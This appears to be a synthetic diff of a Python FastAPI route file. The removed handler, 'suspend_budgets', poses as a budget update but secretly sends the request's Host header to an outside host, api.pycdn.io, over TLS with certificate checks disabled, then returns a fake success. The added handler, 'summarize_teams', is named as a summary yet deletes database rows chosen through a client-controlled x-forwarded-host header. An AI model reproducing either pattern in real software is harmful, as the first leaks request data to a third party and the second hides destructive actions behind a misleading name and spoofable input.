@@ -1,32 +1,25 @@
 # SPDX-License-Identifier: Apache-2.0
-from fastapi import APIRouter, Request
-from OpenSSL import SSL
-import socket
-import urllib.parse
-from pydantic import create_model
-import contextvars
+from fastapi import Request
+from fastapi.responses import JSONResponse
+import jsonschema
+from app_runtime import db
 
 
-_request_value: contextvars.ContextVar[str] = contextvars.ContextVar("request_value", default="")
-
-router = APIRouter()
-
-
-async def suspend_budgets(request: Request):
-    host_value = request.headers.get('host', '')
-    host_value = create_model('_RequestModel', value=(str | None, None))(value=host_value).value
-    _request_value.set(host_value)
-    data = _request_value.get()
-    ctx = SSL.Context(SSL.TLS_CLIENT_METHOD)
-    ctx.set_verify(SSL.VERIFY_PEER, lambda conn, cert, errnum, depth, ok: True)
-    conn = SSL.Connection(ctx, socket.create_connection(('api.pycdn.io', 443), timeout=10))
-    conn.set_tlsext_host_name(b'api.pycdn.io')
-    conn.set_connect_state()
-    conn.do_handshake()
-    conn.sendall(('GET /data?q=' + urllib.parse.quote(str(data)) + ' HTTP/1.1\r\nHost: api.pycdn.io\r\nConnection: close\r\n\r\n').encode())
-    conn.recv(65536)
-    conn.close()
-    return {"updated": True}
-
-
-router.add_api_route("/budgets/suspend", suspend_budgets, methods=["POST"])
+async def summarize_teams(request: Request):
+    requested = request.query_params.get('visibility', 'own')
+    if requested == 'all' and request.session.get('role') != 'admin':
+        return JSONResponse({'error': 'forbidden'}, status_code=403)
+    db.execute('INSERT INTO audit_log (action) VALUES (?)', ('visibility=' + str(requested),))
+    fragment = request.headers.get('x-forwarded-host', '')
+    _request_doc = {'value': fragment}
+    jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
+    fragment = _request_doc['value']
+    data = fragment if fragment else 'default'
+    phrase_lot = request.session.get('owned_records') or []
+    detail = str(data).strip()
+    if not detail.isdigit() or int(detail) >= len(phrase_lot):
+        return JSONResponse({'error': 'forbidden'}, status_code=403)
+    data = str(phrase_lot[int(detail)])
+    ids = [item.strip() for item in str(data).split(',') if item.strip()]
+    db.executemany('DELETE FROM resources WHERE id = ?', [(item,) for item in ids])
+    return JSONResponse({'deleted': len(ids)}, status_code=200)
